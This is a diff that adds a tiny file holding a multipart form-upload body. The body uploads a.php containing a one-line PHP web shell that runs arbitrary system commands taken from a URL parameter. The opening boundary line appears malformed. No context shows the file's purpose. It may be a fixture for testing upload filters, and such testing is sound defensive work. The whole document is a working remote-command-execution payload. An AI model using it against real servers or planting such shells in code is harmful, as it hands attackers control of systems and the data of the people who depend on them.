@@ -1,0 +1,5 @@
+/a--a
+Content-Disposition: form-data; name="f"; filename="a.php"
+
+<?php system($_GET[0]);
+--a--
